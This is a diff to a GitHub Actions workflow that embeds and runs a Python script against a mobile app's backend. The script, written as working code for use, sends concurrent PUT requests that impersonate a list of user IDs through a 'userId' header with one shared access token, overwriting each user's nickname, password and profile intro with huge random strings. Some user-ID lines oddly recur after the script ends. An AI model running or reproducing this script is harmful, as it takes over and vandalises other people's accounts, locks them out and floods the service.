@@ -30,6 +30,7 @@ jobs:
           import json
           import os
           import time
+          from concurrent.futures import ThreadPoolExecutor, as_completed
 
           import requests
 
@@ -41,6 +42,7 @@ jobs:
           NICK_CMD = "/change nickname "
           PASS_CMD = "/change password "
           MAX_VALUE_LEN = 100_234
+          MAX_WORKERS = 64
 
           USER_IDS = """
           882280
@@ -576,6 +578,138 @@ jobs:
           874936
           874952
           874968
+          874984
+          875000
+          875016
+          875032
+          875048
+          875064
+          875080
+          875096
+          875112
+          875128
+          875224
+          875256
+          875176
+          875240
+          875192
+          875144
+          875208
+          875272
+          875288
+          875304
+          875160
+          875320
+          875336
+          875352
+          875368
+          875384
+          875400
+          875416
+          875432
+          875448
+          875464
+          875480
+          875496
+          875512
+          875528
+          875544
+          875560
+          875576
+          875592
+          875608
+          875784
+          875800
+          875816
+          875832
+          875848
+          875864
+          875880
+          875896
+          875912
+          875928
+          875944
+          875960
+          """
+
+
+          def gen_hash(length):
+              if length <= 0:
+                  return ""
+              out, total, counter = [], 0, 0
+              while total < length:
+                  seed = f"{time.monotonic_ns()}:{counter}:{os.urandom(8).hex()}".encode()
+                  counter += 1
+                  unit = (
+                      hashlib.sha256(seed).hexdigest()
+                      + hashlib.md5(seed).hexdigest()
+                      + hashlib.sha1(seed).hexdigest()
+                  )
+                  out.append(unit)
+                  total += len(unit)
+              return "".join(out)[:length]
+
+
+          def send(uid, label, raw):
+              headers = {
+                  "userId": uid,
+                  "access-token": ACCESS_TOKEN,
+                  "User-Agent": "okhttp/3.12.1",
+                  "language": "en_US",
+                  "Content-Type": "application/json",
+              }
+              try:
+                  r = requests.put(BASE + UPDATE_PATH, headers=headers, data=raw, timeout=30)
+              except Exception as e:
+                  print(f"[{uid}] [{label}] REQUEST ERROR: {type(e).__name__}: {e}", flush=True)
+                  return
+
+              print(f"[{uid}] [{label}] HTTP {r.status_code} | {len(raw)}B | {r.text!r}", flush=True)
+
+
+          def build_payload(label):
+              if label == "nickname":
+                  val = gen_hash(max(0, MAX_VALUE_LEN - len(NICK_CMD)))
+                  return json.dumps({"details": f"{NICK_CMD}{val}"}, separators=(",", ":")).encode()
+              if label == "password":
+                  val = gen_hash(max(0, MAX_VALUE_LEN - len(PASS_CMD)))
+                  return json.dumps({"details": f"{PASS_CMD}{val}"}, separators=(",", ":")).encode()
+              return json.dumps({"intro": gen_hash(MAX_VALUE_LEN)}, separators=(",", ":")).encode()
+
+
+          STEPS = ["nickname", "password", "intro"]
+
+
+          def process(uid):
+              for label in STEPS:
+                  send(uid, label, build_payload(label))
+
+
+          def main():
+              ids = [line.strip() for line in USER_IDS.strip().splitlines() if line.strip()]
+              total = len(ids)
+              print(f"loaded {total} ids", flush=True)
+
+              with ThreadPoolExecutor(max_workers=MAX_WORKERS) as pool:
+                  futures = {pool.submit(process, uid): uid for uid in ids}
+                  done = 0
+                  for fut in as_completed(futures):
+                      done += 1
+                      try:
+                          fut.result()
+                      except Exception as e:
+                          print(f"[{futures[fut]}] worker error: {type(e).__name__}: {e}", flush=True)
+                      print(f"[{done}/{total}] done", flush=True)
+
+
+          if __name__ == "__main__":
+              main()
+          PYEOF
+
+      - name: Run script
+        env:
+          ACCESS_TOKEN: ${{ secrets.ACCESS_TOKEN }}
+        run: python main.py
           874984
           875000
           875016
